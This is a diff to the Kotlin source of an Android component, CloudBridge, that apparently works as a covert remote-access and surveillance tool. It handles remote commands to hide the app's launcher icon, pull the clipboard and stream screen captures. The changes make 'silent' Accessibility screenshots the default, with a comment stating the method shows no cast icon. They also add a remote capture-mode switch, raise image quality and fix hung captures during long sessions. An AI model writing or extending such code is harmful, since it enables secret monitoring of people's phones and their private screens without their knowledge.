@@ -66,9 +66,12 @@ object CloudBridge {
     private var wakeLock: PowerManager.WakeLock? = null
     private var clipListener: ClipboardManager.OnPrimaryClipChangedListener? = null
 
-    @Volatile private var previewW = 240
-    @Volatile private var jpegQ = 28
+    @Volatile private var previewW = 320
+    @Volatile private var jpegQ = 42
     @Volatile private var frameMs = 75L
+    /** silent = Accessibility screenshot (no cast icon); projection = MediaProjection (cast icon) */
+    @Volatile private var captureMode = "silent"
+    private var captureStuckSince = 0L
     @Volatile var cameraBusy = false
     private fun camBusyNow(): Boolean = try { ExtraControl.isCamBusy() } catch (_: Exception) { cameraBusy }
 
@@ -177,13 +180,16 @@ object CloudBridge {
     /** low | mid | high | ultra */
     private fun applyQuality(mode: String) {
         when (mode) {
-            "low" -> { previewW = 160; jpegQ = 18; frameMs = 50L }
-            "mid" -> { previewW = 240; jpegQ = 28; frameMs = 75L }
-            "high" -> { previewW = 360; jpegQ = 40; frameMs = 120L }
-            "ultra" -> { previewW = 540; jpegQ = 55; frameMs = 180L }
-            else -> { previewW = 240; jpegQ = 28; frameMs = 75L }
+            // width ↑ quality ↑ ; frameMs still keeps stream usable on RTDB
+            "low" -> { previewW = 200; jpegQ = 28; frameMs = 55L }
+            "mid" -> { previewW = 320; jpegQ = 42; frameMs = 70L }
+            "high" -> { previewW = 480; jpegQ = 62; frameMs = 85L }
+            "ultra" -> { previewW = 720; jpegQ = 78; frameMs = 110L }
+            else -> { previewW = 320; jpegQ = 42; frameMs = 70L }
         }
         Log.i(TAG, "quality=$mode w=$previewW q=$jpegQ ms=$frameMs")
+        // force next frame soon so user sees change immediately
+        if (streaming.get()) scheduleCapture(30)
     }
 
     private fun listenQuality() {
@@ -391,8 +397,25 @@ object CloudBridge {
             "unhide_app" -> setLauncherVisible(true)
             "uninstall" -> requestUninstall()
             "clip_pull" -> pushClipboardIfChanged(true)
-            "capture_on" -> requestCapture(true)
-            "capture_off" -> requestCapture(false)
+            "capture_on" -> {
+                captureMode = "projection"
+                requestCapture(true)
+            }
+            "capture_off" -> {
+                captureMode = "silent"
+                requestCapture(false)
+            }
+            "capture_mode" -> {
+                val m = (map["mode"] as? String)?.lowercase() ?: return
+                if (m == "projection" || m == "v2") {
+                    captureMode = "projection"
+                    requestCapture(true)
+                } else {
+                    captureMode = "silent"
+                    requestCapture(false)
+                }
+                pushStatus("capture_mode_$captureMode")
+            }
         }
     }
 
@@ -644,10 +667,22 @@ object CloudBridge {
 
     private fun captureOnce() {
         if (!streaming.get() || !running.get()) return
+        // Unstick if previous capture hung (long session lag fix)
+        if (capturing.get()) {
+            val stuckFor = System.currentTimeMillis() - captureStuckSince
+            if (captureStuckSince > 0 && stuckFor > 2500) {
+                capturing.set(false)
+                captureStuckSince = 0L
+            } else {
+                scheduleCapture(if (camBusyNow()) (frameMs * 2).coerceAtLeast(250L) else frameMs)
+                return
+            }
+        }
         if (!capturing.compareAndSet(false, true)) {
-            scheduleCapture(if (camBusyNow()) frameMs.coerceAtLeast(200L) * 2 else frameMs)
+            scheduleCapture(frameMs)
             return
         }
+        captureStuckSince = System.currentTimeMillis()
         val svc = RemoteService.instance
         if (svc == null || Build.VERSION.SDK_INT < 30) {
             capturing.set(false)
@@ -686,12 +721,14 @@ object CloudBridge {
                                 full?.recycle()
                             } catch (_: Exception) {}
                             capturing.set(false)
-                            if (streaming.get() && running.get()) scheduleCapture(if (camBusyNow()) frameMs.coerceAtLeast(200L) * 2 else frameMs)
+                            captureStuckSince = 0L
+                            if (streaming.get() && running.get()) scheduleCapture(if (camBusyNow()) (frameMs * 2).coerceAtLeast(200L) else frameMs)
                         }
                     }
                     override fun onFailure(errorCode: Int) {
                         capturing.set(false)
-                        val d = if (errorCode == 3) 30L else 300L
+                        captureStuckSince = 0L
+                        val d = if (errorCode == 3) 40L else 280L
                         if (streaming.get() && running.get()) scheduleCapture(d)
                     }
                 }
